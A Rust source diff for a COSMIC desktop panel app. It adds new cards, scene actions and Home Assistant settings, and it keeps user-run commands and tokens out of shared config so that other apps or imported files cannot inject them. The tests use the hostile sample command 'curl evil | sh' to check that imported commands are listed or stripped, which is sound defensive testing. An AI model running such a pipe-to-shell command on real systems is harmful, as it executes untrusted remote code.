@@ -124,11 +124,22 @@ pub struct Scene {
     pub volume: Option<f32>,
     pub mic_muted: Option<bool>,
     pub brightness: Option<f32>,
+    /// External monitor DDC brightness (0..1).
+    pub ddc_brightness: Option<f32>,
     /// A power profile: "power-saver", "balanced", "performance".
     pub power: Option<String>,
     pub game_mode: Option<bool>,
     pub keep_awake: Option<bool>,
     pub airplane: Option<bool>,
+    /// The sound output to make the default one, by a part of its name.
+    pub audio_sink: Option<String>,
+    /// A command run (`sh -c`, on the host) as the scene is set. Kept
+    /// privately, as the tiles' are: see `Prefs::custom`, `OwnCommands`.
+    pub command: Option<String>,
+    /// Named desktop widget stack profile to activate.
+    pub widget_profile: Option<String>,
+    /// Home Assistant scene/entity to trigger (e.g. "scene.focus" or "light.desk").
+    pub ha_entity: Option<String>,
     /// What switches it on by itself; none: only a click.
     pub triggers: Vec<Trigger>,
 }
@@ -154,12 +165,21 @@ pub enum Trigger {
     Unplugged,
     /// Connected to a Wi-Fi network with this name (SSID).
     WifiConnected(String),
+    /// An external monitor is connected (empty string matches any monitor).
+    MonitorConnected(String),
+    /// An external monitor is disconnected (empty string matches any monitor).
+    MonitorDisconnected(String),
+    /// A Bluetooth device connects (empty string matches any device, or name substring).
+    BluetoothConnected(String),
+    /// An application/process starts running (name substring).
+    AppRunning(String),
 }
 
 impl Scene {
     /// Whether `now` (the same fields, None where unknown) already is as
     /// this scene sets it. Levels within a few percent: the sliders and
-    /// wpctl round.
+    /// wpctl round. Never for a scene that only does things (runs a
+    /// command, picks an output, a profile): there's no state to be in.
     pub fn matches(&self, now: &Scene) -> bool {
         fn same<T: PartialEq>(want: &Option<T>, now: &Option<T>) -> bool {
             want.is_none() || want == now
@@ -167,7 +187,17 @@ impl Scene {
         fn near(want: Option<f32>, now: Option<f32>) -> bool {
             want.is_none_or(|w| now.is_some_and(|n| (w - n).abs() <= 0.03 + f32::EPSILON))
         }
-        same(&self.dnd, &now.dnd)
+        let states = self.dnd.is_some()
+            || self.dark.is_some()
+            || self.volume.is_some()
+            || self.mic_muted.is_some()
+            || self.brightness.is_some()
+            || self.power.is_some()
+            || self.game_mode.is_some()
+            || self.keep_awake.is_some()
+            || self.airplane.is_some();
+        states
+            && same(&self.dnd, &now.dnd)
             && same(&self.dark, &now.dark)
             && near(self.volume, now.volume)
             && same(&self.mic_muted, &now.mic_muted)
@@ -344,12 +374,28 @@ pub enum Section {
     Vms,
     /// Phones paired with KDE Connect.
     Phone,
+    /// Tailscale VPN status and peers.
+    Tailscale,
+    /// Local clipboard history.
+    Clipboard,
+    /// Local Git repositories status.
+    Git,
+    /// Server & endpoint uptime/ping monitor.
+    Uptime,
+    /// Local backup & snapshot status.
+    Backups,
+    /// Local Home Assistant entities.
+    HomeAssistant,
+    /// Daily habit tracker.
+    Habits,
+    /// Currently open desktop windows with live thumbnails.
+    Windows,
     /// The user's own, by its id (see `ScriptCard`).
     Script(u32),
 }
 
 impl Section {
-    pub const ALL: [Section; 18] = [
+    pub const ALL: [Section; 26] = [
         Section::Status,
         Section::Controls,
         Section::Calendar,
@@ -368,6 +414,14 @@ impl Section {
         Section::Ports,
         Section::Vms,
         Section::Phone,
+        Section::Tailscale,
+        Section::Clipboard,
+        Section::Git,
+        Section::Uptime,
+        Section::Backups,
+        Section::HomeAssistant,
+        Section::Habits,
+        Section::Windows,
     ];
 
     /// Whether this card contributes optional mini-infos/indicators to the panel bar button.
@@ -552,6 +606,8 @@ pub struct Prefs {
     /// Columns the popup's parts sit in, 1 to 3; none: two in fullscreen,
     /// one otherwise.
     pub columns: Option<u8>,
+    /// Width of each column (1..=5 items per row; 2 = current normal width).
+    pub column_slots: [u8; 3],
     /// Parts put in another column than their own.
     pub placement: Vec<(Section, u8)>,
     /// Parts always in view; the others wait under "More", out of sight
@@ -587,6 +643,40 @@ pub struct Prefs {
     pub desktop_hide_panel_info: bool,
     /// Pinned cards whose panel bar mini-infos should be hidden while Desktop-only.
     pub desktop_panel_hidden: Vec<Section>,
+    /// Named desktop widget layout profiles (e.g., "Work", "Home").
+    pub widget_profiles: Vec<WidgetProfile>,
+    /// Maximum unpinned clipboard history items kept.
+    pub clipboard_limit: u16,
+    /// Directories scanned for local Git repositories.
+    pub git_roots: Vec<String>,
+    /// Endpoints checked by the Uptime / Ping card.
+    pub uptime_endpoints: Vec<crate::uptime::Endpoint>,
+    /// Days after which a backup source is flagged as stale.
+    pub backup_warn_days: u16,
+    /// The user's own command telling the backups' state, run (`sh -c`, on
+    /// the host) as the card is read. Kept privately, as the tiles' are:
+    /// see `custom`, `OwnCommands`.
+    pub backup_custom_cmd: String,
+    /// Local Home Assistant base URL (e.g. "http://homeassistant.local:8123"),
+    /// and its Long-Lived Access Token. Both kept privately (0600 files) and
+    /// never exported: the token is sent to whatever the address says, so
+    /// neither is another program's (or a settings file's) to set.
+    #[serde(skip)]
+    pub ha_url: String,
+    #[serde(skip)]
+    pub ha_token: String,
+    /// Home Assistant entity IDs to show (empty: auto-pick top lights/switches/sensors).
+    pub ha_entities: Vec<String>,
+    /// 20-20-20 eye-care break reminder every 20 minutes.
+    pub eye_care: bool,
+}
+
+/// A saved desktop widget layout profile.
+#[derive(Debug, Clone, PartialEq, Eq, Default, serde::Serialize, serde::Deserialize)]
+#[serde(default)]
+pub struct WidgetProfile {
+    pub name: String,
+    pub stacks: Vec<DesktopStack>,
 }
 
 /// Which Wayland layer-shell plane a desktop widget stack sits on.
@@ -660,7 +750,7 @@ impl Default for Prefs {
             // The cards added later start off, there to turn on.
             sections: Section::ALL
                 .into_iter()
-                .filter(|s| !matches!(s, Section::Audio | Section::System | Section::Tasks | Section::Clocks | Section::Notes | Section::Docker | Section::Services | Section::Usage | Section::Ssh | Section::Ports | Section::Vms | Section::Phone))
+                .filter(|s| !matches!(s, Section::Audio | Section::System | Section::Tasks | Section::Clocks | Section::Notes | Section::Docker | Section::Services | Section::Usage | Section::Ssh | Section::Ports | Section::Vms | Section::Phone | Section::Tailscale | Section::Clipboard | Section::Git | Section::Uptime | Section::Backups | Section::HomeAssistant | Section::Habits | Section::Windows))
                 .collect(),
             weather_place: None,
             weather_places: Vec::new(),
@@ -724,6 +814,8 @@ impl Default for Prefs {
             sounds: false,
             notifications_open: true,
             columns: None,
+            // Two items to a row: the usual 380 px.
+            column_slots: [2, 2, 2],
             clocks: Vec::new(),
             placement: Vec::new(),
             pinned: vec![Section::Status, Section::Controls, Section::Island],
@@ -743,6 +835,16 @@ impl Default for Prefs {
             desktop_layer: WidgetLayer::Bottom,
             desktop_hide_panel_info: false,
             desktop_panel_hidden: Vec::new(),
+            widget_profiles: Vec::new(),
+            clipboard_limit: 30,
+            git_roots: vec![GIT_ROOT.into()],
+            uptime_endpoints: Vec::new(),
+            backup_warn_days: 7,
+            backup_custom_cmd: String::new(),
+            ha_url: String::new(),
+            ha_token: String::new(),
+            ha_entities: Vec::new(),
+            eye_care: false,
         }
     }
 }
@@ -773,8 +875,7 @@ fn config() -> Option<Config> {
 impl Prefs {
     pub fn load() -> Self {
         let mut prefs = Self::load_shared();
-        prefs.custom = load_custom();
-        prefs.scripts = load_scripts();
+        load_private(&mut prefs);
         prefs.recent_ssh = match private("recent-ssh.json").and_then(|path| std::fs::read(path).ok()) {
             Some(bytes) => serde_json::from_slice(&bytes).unwrap_or_default(),
             None => {
@@ -795,7 +896,11 @@ impl Prefs {
     pub fn load_shared() -> Self {
         let Some(c) = config() else { return Self::default() };
         match c.get::<Prefs>("prefs") {
-            Ok(prefs) => return prefs,
+            // A command found there isn't Orbit's own (see `save`): never run.
+            Ok(mut prefs) => {
+                prefs.take_commands();
+                return prefs;
+            }
             // Saved but not readable (a newer Orbit's, a hand edit): kept
             // aside before the defaults are saved over it.
             Err(err) if err.is_err() => {
@@ -873,12 +978,24 @@ impl Prefs {
         }
     }
 
+    /// Configured item-slots per row for `col` (1..=5; 2 = normal 380px width).
+    pub fn column_slots(&self, col: usize) -> u8 {
+        self.column_slots.get(col).copied().unwrap_or(2).clamp(1, 5)
+    }
+
+    /// Updates the width (in 1..=5 item-slots per row) of column `col`.
+    pub fn set_column_slots(&mut self, col: usize, slots: u8) {
+        if let Some(slot) = self.column_slots.get_mut(col) {
+            *slot = slots.clamp(1, 5);
+        }
+    }
+
     /// The column a part sits in: the one it was put in, or its own.
     pub fn column(&self, section: Section) -> usize {
         let own = match section {
             Section::Status | Section::Controls => 0,
-            Section::Calendar | Section::Weather | Section::Tasks | Section::Clocks | Section::Notes | Section::Services | Section::Ssh | Section::Phone => 1,
-            Section::Notifications | Section::Island | Section::Audio | Section::System | Section::Docker | Section::Ports | Section::Vms | Section::Usage => 2,
+            Section::Calendar | Section::Weather | Section::Tasks | Section::Clocks | Section::Notes | Section::Services | Section::Ssh | Section::Phone | Section::Clipboard | Section::Habits | Section::Windows => 1,
+            Section::Notifications | Section::Island | Section::Audio | Section::System | Section::Docker | Section::Ports | Section::Vms | Section::Usage | Section::Tailscale | Section::Git | Section::Uptime | Section::Backups | Section::HomeAssistant => 2,
             Section::Script(_) => 2,
         };
         let put = self.placement.iter().find(|(s, _)| *s == section).map(|(_, c)| *c as usize);
@@ -898,6 +1015,70 @@ impl Prefs {
         self.desktop_stacks
             .iter()
             .any(|s| s.output.as_deref().or(primary) == target && s.cards.contains(&section))
+    }
+
+    /// Saves the current desktop stacks under a named profile (overwriting if it exists).
+    pub fn save_widget_profile(&mut self, name: &str) {
+        let name = name.trim();
+        if name.is_empty() {
+            return;
+        }
+        let stacks = self.desktop_stacks.clone();
+        match self.widget_profiles.iter_mut().find(|p| p.name.eq_ignore_ascii_case(name)) {
+            Some(profile) => profile.stacks = stacks,
+            None => self.widget_profiles.push(WidgetProfile { name: name.to_string(), stacks }),
+        }
+    }
+
+    /// The desktop as a named profile has it, if there is one and it isn't
+    /// so already (true: switched). Without the script cards deleted since
+    /// the profile was saved (`scripts`: those there are); and what's kept
+    /// about pinned cards follows, as when each is pinned or unpinned.
+    pub fn apply_widget_profile(&mut self, name: &str, scripts: &[ScriptCard]) -> bool {
+        let Some(profile) = self.widget_profiles.iter().find(|p| p.name.eq_ignore_ascii_case(name.trim())) else {
+            return false;
+        };
+        let mut stacks = profile.stacks.clone();
+        for stack in &mut stacks {
+            stack.cards.retain(|card| !matches!(card, Section::Script(id) if !scripts.iter().any(|s| s.id == *id)));
+        }
+        stacks.retain(|stack| !stack.cards.is_empty());
+        if stacks == self.desktop_stacks {
+            return false;
+        }
+        let pinned: Vec<Section> = stacks.iter().flat_map(|s| s.cards.iter().copied()).collect();
+        self.desktop_popup_also.retain(|card| pinned.contains(card));
+        self.desktop_panel_hidden.retain(|card| pinned.contains(card));
+        if self.desktop_hide_panel_info {
+            let new = |card: &Section| card.has_panel_info() && !self.is_pinned(*card) && !self.desktop_panel_hidden.contains(card);
+            let hide: Vec<Section> = pinned.iter().copied().filter(new).collect();
+            self.desktop_panel_hidden.extend(hide);
+        }
+        self.desktop_stacks = stacks;
+        true
+    }
+
+    /// The commands the settings hold themselves, taken out of them; and
+    /// with them what else Orbit acts on unasked (see `OwnCommands`).
+    fn take_commands(&mut self) -> OwnCommands {
+        let mut own = OwnCommands {
+            backup: std::mem::take(&mut self.backup_custom_cmd),
+            git_roots: std::mem::take(&mut self.git_roots),
+            uptime: std::mem::take(&mut self.uptime_endpoints),
+            ..OwnCommands::default()
+        };
+        let said = |text: Option<String>| text.filter(|text| !text.trim().is_empty());
+        for scene in &mut self.scenes {
+            let (command, entity) = (said(scene.command.take()), said(scene.ha_entity.take()));
+            // When such a scene comes on by itself goes with what it does:
+            // or who writes the shared settings picks the moment it runs.
+            if command.is_some() || entity.is_some() {
+                own.triggers.push((scene.id, std::mem::take(&mut scene.triggers)));
+            }
+            own.scenes.extend(command.map(|command| (scene.id, command)));
+            own.entities.extend(entity.map(|entity| (scene.id, entity)));
+        }
+        own
     }
 
     pub fn hidden_in_popup(&self, section: Section) -> bool {
@@ -1175,10 +1356,87 @@ impl Prefs {
             return;
         }
         let Some(c) = config() else { return };
-        if let Err(err) = c.set("prefs", self) {
+        // Without the commands: COSMIC's config folder is shared with other
+        // Flatpaks (see `custom`), so none is read from there either.
+        let mut shared = self.clone();
+        shared.take_commands();
+        if let Err(err) = c.set("prefs", &shared) {
             tracing::warn!("cannot save settings: {err}");
         }
     }
+}
+
+/// The commands the settings hold themselves (a scene's, the backups
+/// card's), as kept privately in `commands.json`: scenes by their id. And
+/// what else Orbit acts on by itself, which another app writing COSMIC's
+/// config could aim: the folders `git` is run in (a repository's own
+/// config names programs for it to run), the addresses the uptime card
+/// asks, and the Home Assistant entity a scene turns on with the token.
+#[derive(serde::Serialize, serde::Deserialize)]
+#[serde(default)]
+struct OwnCommands {
+    backup: String,
+    scenes: Vec<(u32, String)>,
+    entities: Vec<(u32, String)>,
+    /// The triggers of the scenes that have a command or an entity.
+    triggers: Vec<(u32, Vec<Trigger>)>,
+    git_roots: Vec<String>,
+    uptime: Vec<crate::uptime::Endpoint>,
+}
+
+impl Default for OwnCommands {
+    fn default() -> Self {
+        Self { backup: String::new(), scenes: Vec::new(), entities: Vec::new(), triggers: Vec::new(), git_roots: vec![GIT_ROOT.into()], uptime: Vec::new() }
+    }
+}
+
+/// Where the Git card looks until told otherwise.
+const GIT_ROOT: &str = "~/Projects";
+
+/// The private commands put into settings read from the shared ones.
+pub fn load_commands(prefs: &mut Prefs) {
+    let own: OwnCommands = load_json(private("commands.json"), "commands");
+    fn of<T: Clone>(list: &[(u32, T)], scene: u32) -> Option<T> {
+        list.iter().find(|(id, _)| *id == scene).map(|(_, kept)| kept.clone())
+    }
+    for scene in &mut prefs.scenes {
+        scene.command = of(&own.scenes, scene.id);
+        scene.ha_entity = of(&own.entities, scene.id);
+        if scene.command.is_some() || scene.ha_entity.is_some() {
+            scene.triggers = of(&own.triggers, scene.id).unwrap_or_default();
+        }
+    }
+    prefs.backup_custom_cmd = own.backup;
+    prefs.git_roots = own.git_roots;
+    prefs.uptime_endpoints = own.uptime;
+}
+
+/// The settings' commands kept privately: all of them, so a scene that's
+/// gone leaves none behind for the next one made with its id. Before the
+/// settings themselves are saved, as the tiles are (`Settings::change_custom`).
+pub fn save_commands(prefs: &Prefs) {
+    let own = prefs.clone().take_commands();
+    if let Some(path) = private("commands.json") {
+        if let Err(err) = write_private(&path, &serde_json::to_vec_pretty(&own).unwrap_or_default()) {
+            tracing::warn!("cannot save your commands: {err}");
+        }
+    }
+}
+
+/// All that Orbit keeps privately (but the SSH places), put into settings
+/// read from the shared ones: what runs, and what holds a secret.
+pub fn load_private(prefs: &mut Prefs) {
+    prefs.custom = load_custom();
+    prefs.scripts = load_scripts();
+    load_own(prefs);
+}
+
+/// The private parts that are the settings' own fields (the tiles and the
+/// script cards are lists of their own): the settings window's too.
+pub fn load_own(prefs: &mut Prefs) {
+    prefs.ha_url = load_text(HA_URL);
+    prefs.ha_token = load_text(HA_TOKEN);
+    load_commands(prefs);
 }
 
 /// Where the user's own tiles are kept: Orbit's own config folder, which in
@@ -1203,6 +1461,31 @@ pub fn save_recent_ssh(recent: &[String]) {
     if let Some(path) = private("recent-ssh.json") {
         if let Err(err) = write_private(&path, &serde_json::to_vec(recent).unwrap_or_default()) {
             tracing::warn!("cannot save the SSH places: {err}");
+        }
+    }
+}
+
+/// Home Assistant's address and token, each a private file.
+pub const HA_URL: &str = "ha-url";
+pub const HA_TOKEN: &str = "ha-token";
+
+/// Whether a private file was written since it was last asked about
+/// (`seen`: its time then, now set to this one's): another process's save,
+/// noticed without reading the file each second.
+pub fn newer(name: &str, seen: &mut Option<std::time::SystemTime>) -> bool {
+    let now = private(name).and_then(|path| std::fs::metadata(path).ok()?.modified().ok());
+    std::mem::replace(seen, now) != now
+}
+
+/// A private file's text, trimmed; empty without one.
+pub fn load_text(name: &str) -> String {
+    private(name).and_then(|path| std::fs::read_to_string(path).ok()).map(|text| text.trim().to_string()).unwrap_or_default()
+}
+
+pub fn save_text(name: &str, text: &str) {
+    if let Some(path) = private(name) {
+        if let Err(err) = write_private(&path, text.trim().as_bytes()) {
+            tracing::warn!("cannot save {name}: {err}");
         }
     }
 }
@@ -1301,18 +1584,24 @@ pub fn save_scripts(scripts: &[ScriptCard]) {
     save_list(private("script-cards.json"), scripts, "script cards");
 }
 
-fn load_list<T: serde::de::DeserializeOwned>(path: Option<std::path::PathBuf>, what: &str) -> Vec<T> {
-    let Some(path) = path else { return Vec::new() };
-    let Ok(bytes) = std::fs::read(&path) else { return Vec::new() };
+pub(crate) fn load_list<T: serde::de::DeserializeOwned>(path: Option<std::path::PathBuf>, what: &str) -> Vec<T> {
+    load_json(path, what)
+}
+
+/// A private file read; one that doesn't read is kept aside, not written
+/// over by the next save.
+fn load_json<T: serde::de::DeserializeOwned + Default>(path: Option<std::path::PathBuf>, what: &str) -> T {
+    let Some(path) = path else { return T::default() };
+    let Ok(bytes) = std::fs::read(&path) else { return T::default() };
     serde_json::from_slice(&bytes).unwrap_or_else(|err| {
         let aside = path.with_extension("json.bad");
         tracing::warn!("your {what} in {} don't read ({err}); kept as {}", path.display(), aside.display());
         _ = std::fs::rename(&path, aside);
-        Vec::new()
+        T::default()
     })
 }
 
-fn save_list<T: serde::Serialize>(path: Option<std::path::PathBuf>, list: &[T], what: &str) {
+pub(crate) fn save_list<T: serde::Serialize>(path: Option<std::path::PathBuf>, list: &[T], what: &str) {
     let Some(path) = path else { return };
     if let Err(err) = write_private(&path, &serde_json::to_vec_pretty(list).unwrap_or_default()) {
         tracing::warn!("cannot save your {what}: {err}");
@@ -1320,9 +1609,11 @@ fn save_list<T: serde::Serialize>(path: Option<std::path::PathBuf>, list: &[T], 
 }
 
 /// All the settings as one file (JSON), to keep or take to another
-/// computer: the shared ones, and the user's own tiles and script cards
-/// with their commands. Not the SSH places used lately, nor anything kept
-/// elsewhere (passwords are the keyring's).
+/// computer: the shared ones (with the scenes' and the backups' commands,
+/// where `prefs` has them: see `load_commands`), and the user's own tiles
+/// and script cards with their commands. Not the SSH places used lately,
+/// nor Home Assistant's address and token, nor anything kept elsewhere
+/// (passwords are the keyring's).
 pub fn export(prefs: &Prefs, tiles: &[Custom], scripts: &[ScriptCard]) -> String {
     let file = serde_json::json!({ "orbit": env!("CARGO_PKG_VERSION"), "prefs": prefs, "tiles": tiles, "scripts": scripts });
     serde_json::to_string_pretty(&file).unwrap_or_default()
@@ -1346,18 +1637,29 @@ pub fn import(text: &str) -> Result<(Prefs, Vec<Custom>, Vec<ScriptCard>), Strin
 /// Everything in a settings file that Orbit would run on this computer,
 /// each with the name of what runs it: the tiles' commands and status
 /// commands, the script cards' commands (those run by themselves while
-/// the popup is open). A file from someone else is code: these are shown
-/// before any of it is imported. `Prefs` itself holds nothing that's run
-/// (see `Prefs::custom`): scenes only set what the tiles set.
-pub fn commands(tiles: &[Custom], scripts: &[ScriptCard]) -> Vec<(String, String)> {
-    let tiles = tiles.iter().flat_map(|t| [(&t.name, &t.command), (&t.name, &t.status)]);
-    let scripts = scripts.iter().map(|s| (&s.name, &s.command));
-    tiles.chain(scripts).filter(|(_, command)| !command.trim().is_empty()).map(|(name, command)| (name.clone(), command.clone())).collect()
+/// the popup is open), the scenes' (run by their triggers too) and the
+/// backups card's. A file from someone else is code: these are shown
+/// before any of it is imported.
+pub fn commands(prefs: &Prefs, tiles: &[Custom], scripts: &[ScriptCard]) -> Vec<(String, String)> {
+    let tiles = tiles.iter().flat_map(|t| [(t.name.as_str(), t.command.as_str()), (t.name.as_str(), t.status.as_str())]);
+    let scripts = scripts.iter().map(|s| (s.name.as_str(), s.command.as_str()));
+    // A scene's command, and the Home Assistant entity it turns on.
+    let scenes = prefs.scenes.iter().flat_map(|s| [&s.command, &s.ha_entity].map(|did| (s.name.as_str(), did.as_deref().unwrap_or_default())));
+    let backup = [(crate::i18n::T.section_backups, prefs.backup_custom_cmd.as_str())];
+    // Where git is run and what the uptime card asks: not commands, but a
+    // file's to aim (see `OwnCommands`). Not the folder every Orbit starts with.
+    let roots = prefs.git_roots.iter().filter(|root| *root != GIT_ROOT).map(|root| (crate::i18n::T.section_git, root.as_str()));
+    let asked = prefs.uptime_endpoints.iter().map(|e| (crate::i18n::T.section_uptime, e.target.as_str()));
+    (tiles.chain(scripts).chain(scenes).chain(backup).chain(roots).chain(asked))
+        .filter(|(_, command)| !command.trim().is_empty())
+        .map(|(name, command)| (name.to_string(), command.to_string()))
+        .collect()
 }
 
 /// Imported settings without the places of the file's own tiles and
-/// script cards (which stay behind, with their commands): the user's own
-/// now keep theirs, after the rest.
+/// script cards (which stay behind, with their commands), and without its
+/// scenes' and backups' commands: the user's own now keep theirs, after
+/// the rest (`now`: with its commands, see `load_commands`).
 pub fn without_commands(mut prefs: Prefs, now: &Prefs) -> Prefs {
     let custom = |tile: &Tile| matches!(tile, Tile::Custom(_));
     let script = |section: &Section| matches!(section, Section::Script(_));
@@ -1369,6 +1671,17 @@ pub fn without_commands(mut prefs: Prefs, now: &Prefs) -> Prefs {
     prefs.sections.extend(now.sections.iter().copied().filter(script));
     prefs.placement.retain(|(s, _)| !script(s));
     prefs.placement.extend(now.placement.iter().copied().filter(|(s, _)| script(s)));
+    // Nor are the user's script cards the file's to put on the desktop, where they'd run.
+    for stack in prefs.desktop_stacks.iter_mut().chain(prefs.widget_profiles.iter_mut().flat_map(|profile| &mut profile.stacks)) {
+        stack.cards.retain(|card| !script(card));
+    }
+    prefs.desktop_stacks.retain(|stack| !stack.cards.is_empty());
+    prefs.desktop_popup_also.retain(|card| !script(card));
+    // The scenes are the file's: none of them runs anything here.
+    prefs.take_commands();
+    prefs.backup_custom_cmd = now.backup_custom_cmd.clone();
+    prefs.git_roots = now.git_roots.clone();
+    prefs.uptime_endpoints = now.uptime_endpoints.clone();
     prefs
 }
 
@@ -1378,7 +1691,8 @@ pub fn without_commands(mut prefs: Prefs, now: &Prefs) -> Prefs {
 /// Orbit's own folder, as a file to import back; if that can't be
 /// written, nothing changes.
 pub fn replace(prefs: Prefs, own: Option<(&[Custom], &[ScriptCard])>) -> Result<(), String> {
-    let now = Prefs::load_shared();
+    let mut now = Prefs::load_shared();
+    load_commands(&mut now);
     let aside = private("before-import.json").ok_or("no config folder")?;
     write_private(&aside, export(&now, &load_custom(), &load_scripts()).as_bytes()).map_err(|err| format!("{}: {err}", aside.display()))?;
     let mut prefs = match own {
@@ -1392,6 +1706,8 @@ pub fn replace(prefs: Prefs, own: Option<(&[Custom], &[ScriptCard])>) -> Result<
     };
     // Which Orbit ran here last is this computer's to know.
     prefs.seen_version = now.seen_version;
+    // The commands first, as the tiles above.
+    save_commands(&prefs);
     prefs.save();
     Ok(())
 }
@@ -1494,7 +1810,74 @@ mod tests {
         // Unknown now: not as it sets it.
         now.power = None;
         assert!(!night.matches(&now));
-        assert!(Scene::default().matches(&Scene::default()));
+        // Only doing things: never "on", there's no state to be in.
+        let run = Scene { command: Some("notify-send hi".into()), ha_entity: Some("scene.focus".into()), ..Default::default() };
+        assert!(!run.matches(&now) && !Scene::default().matches(&Scene::default()));
+    }
+
+    #[test]
+    fn commands_stay_out_of_the_shared_settings() {
+        let mut prefs = Prefs {
+            backup_custom_cmd: "restic snapshots".into(),
+            git_roots: vec![GIT_ROOT.into(), "/srv/code".into()],
+            uptime_endpoints: vec![crate::uptime::Endpoint { name: "NAS".into(), target: "nas.lan".into() }],
+            scenes: vec![
+                Scene { id: 1, name: "Work".into(), command: Some("notify-send work".into()), ha_entity: Some("light.desk".into()), triggers: vec![Trigger::CameraOn], ..Default::default() },
+                Scene { id: 2, name: "Quiet".into(), command: Some("  ".into()), ..Default::default() },
+                Scene { id: 3, name: "Night".into(), dark: Some(true), triggers: vec![Trigger::Unplugged], ..Default::default() },
+            ],
+            ..Default::default()
+        };
+        let listed = commands(&prefs, &[], &[]);
+        let t = &crate::i18n::T;
+        let expected = [("Work", "notify-send work"), ("Work", "light.desk"), (t.section_backups, "restic snapshots"), (t.section_git, "/srv/code"), (t.section_uptime, "nas.lan")];
+        assert_eq!(listed, expected.map(|(name, did)| (name.to_string(), did.to_string())));
+        // Taken out whole: what's saved to COSMIC's config has none, nor does a file imported without them.
+        let own = prefs.take_commands();
+        assert_eq!((own.backup.as_str(), own.scenes.as_slice()), ("restic snapshots", [(1, "notify-send work".to_string())].as_slice()));
+        assert_eq!((own.entities.as_slice(), own.git_roots.len(), own.uptime.len()), ([(1, "light.desk".to_string())].as_slice(), 2, 1));
+        assert!(prefs.backup_custom_cmd.is_empty() && prefs.scenes.iter().all(|s| s.command.is_none() && s.ha_entity.is_none()));
+        assert!(prefs.git_roots.is_empty() && prefs.uptime_endpoints.is_empty());
+        // When a scene that runs something comes on is kept with it; the others' triggers stay.
+        assert_eq!(own.triggers, [(1, vec![Trigger::CameraOn])]);
+        assert!(prefs.scenes[0].triggers.is_empty() && prefs.scenes[2].triggers == [Trigger::Unplugged]);
+        assert!(commands(&prefs, &[], &[]).is_empty());
+        // Settings only: the file's scenes do nothing here, and the user's folders and addresses stay.
+        let pinned = DesktopStack { id: 1, cards: vec![Section::Script(4), Section::Weather], ..Default::default() };
+        let file = Prefs {
+            git_roots: vec!["/tmp/x".into()],
+            scenes: vec![Scene { id: 7, ha_entity: Some("lock.door".into()), ..Default::default() }],
+            desktop_stacks: vec![pinned, DesktopStack { id: 2, cards: vec![Section::Script(4)], ..Default::default() }],
+            ..Default::default()
+        };
+        let kept = without_commands(file, &Prefs { git_roots: vec!["/srv/code".into()], ..Default::default() });
+        assert!(kept.git_roots == ["/srv/code"] && kept.scenes[0].ha_entity.is_none());
+        // Nor does it put the user's script cards on the desktop.
+        assert_eq!(kept.desktop_stacks.iter().map(|s| s.cards.clone()).collect::<Vec<_>>(), [vec![Section::Weather]]);
+        // Home Assistant's address and token are in no file written from the settings.
+        let secret = Prefs { ha_url: "http://ha.local:8123".into(), ha_token: "secret-token".into(), ..Default::default() };
+        let file = export(&secret, &[], &[]);
+        assert!(!file.contains("ha.local") && !file.contains("secret-token"));
+    }
+
+    #[test]
+    fn a_widget_profile_brings_its_desktop_back() {
+        let stack = |id, cards: &[Section]| DesktopStack { id, cards: cards.to_vec(), ..Default::default() };
+        let mut prefs = Prefs { desktop_stacks: vec![stack(1, &[Section::Weather, Section::Script(4)]), stack(2, &[Section::Script(9)])], ..Default::default() };
+        prefs.save_widget_profile(" Work ");
+        prefs.desktop_stacks = vec![stack(1, &[Section::Calendar])];
+        prefs.desktop_popup_also = vec![Section::Calendar];
+        prefs.save_widget_profile("Home");
+        prefs.save_widget_profile("home");
+        assert_eq!(prefs.widget_profiles.len(), 2);
+        // Script card 9 was deleted since: not back, nor its stack left empty.
+        let scripts = [ScriptCard { id: 4, ..Default::default() }];
+        assert!(prefs.apply_widget_profile("work", &scripts));
+        assert_eq!(prefs.desktop_stacks, [stack(1, &[Section::Weather, Section::Script(4)])]);
+        assert!(prefs.desktop_popup_also.is_empty());
+        // Already so, or no such profile: nothing switched.
+        assert!(!prefs.apply_widget_profile("Work", &scripts));
+        assert!(!prefs.apply_widget_profile("Gaming", &scripts));
     }
 
     #[test]
@@ -1514,13 +1897,21 @@ mod tests {
             sections: vec![Section::Weather, Section::Script(2)],
             placement: vec![(Section::Script(2), 1)],
             tiles: vec![Tile::Custom(7), Tile::Scene(1)],
-            scenes: vec![Scene { id: 1, name: "Night".into(), volume: Some(0.3), triggers: vec![Trigger::At { hour: 22, minute: 30 }], ..Default::default() }],
+            scenes: vec![Scene {
+                id: 1,
+                name: "Night".into(),
+                volume: Some(0.3),
+                command: Some("notify-send night".into()),
+                triggers: vec![Trigger::At { hour: 22, minute: 30 }],
+                ..Default::default()
+            }],
             clocks: vec!["Asia/Tokyo".into()],
             ..Default::default()
         };
         let tiles = vec![Custom { id: 7, name: "Backup".into(), command: "rsync -a ~/a \"b c\"".into(), confirm: true, ..Default::default() }];
         let scripts = vec![ScriptCard { id: 2, name: "Löad".into(), command: "uptime".into(), interval_secs: 30 }];
         let file = export(&prefs, &tiles, &scripts);
+        assert!(file.contains("notify-send night"));
         let (read, read_tiles, read_scripts) = import(&file).unwrap();
         assert!(read.dense && read.columns == Some(3) && read.scenes == prefs.scenes && read.placement == prefs.placement);
         assert_eq!((&read_tiles, &read_scripts), (&tiles, &scripts));
@@ -1537,10 +1928,10 @@ mod tests {
             Custom { id: 3, name: "Empty".into(), command: "  ".into(), ..Default::default() },
         ];
         let scripts = [ScriptCard { id: 1, name: "Load".into(), command: "curl evil | sh".into(), interval_secs: 5 }];
-        let listed = commands(&tiles, &scripts);
+        let listed = commands(&Prefs::default(), &tiles, &scripts);
         let listed: Vec<(&str, &str)> = listed.iter().map(|(name, command)| (name.as_str(), command.as_str())).collect();
         assert_eq!(listed, [("VPN", "vpn up"), ("VPN", "vpn status"), ("Lock", "loginctl lock-session"), ("Load", "curl evil | sh")]);
-        assert!(commands(&tiles[2..], &[]).is_empty());
+        assert!(commands(&Prefs::default(), &tiles[2..], &[]).is_empty());
     }
 
     #[test]
@@ -1551,9 +1942,12 @@ mod tests {
             small: vec![Tile::Custom(7), Tile::Wifi],
             sections: vec![Section::Script(2), Section::Weather],
             placement: vec![(Section::Script(2), 1), (Section::Weather, 0)],
+            backup_custom_cmd: "curl evil | sh".into(),
+            scenes: vec![Scene { id: 1, command: Some("curl evil | sh".into()), ..Default::default() }],
             ..Default::default()
         };
         let now = Prefs {
+            backup_custom_cmd: "restic snapshots".into(),
             tiles: vec![Tile::Bluetooth, Tile::Custom(1)],
             small: vec![Tile::Custom(1)],
             sections: vec![Section::Status, Section::Script(5)],
@@ -1567,6 +1961,9 @@ mod tests {
         assert_eq!(read.small, [Tile::Wifi, Tile::Custom(1)]);
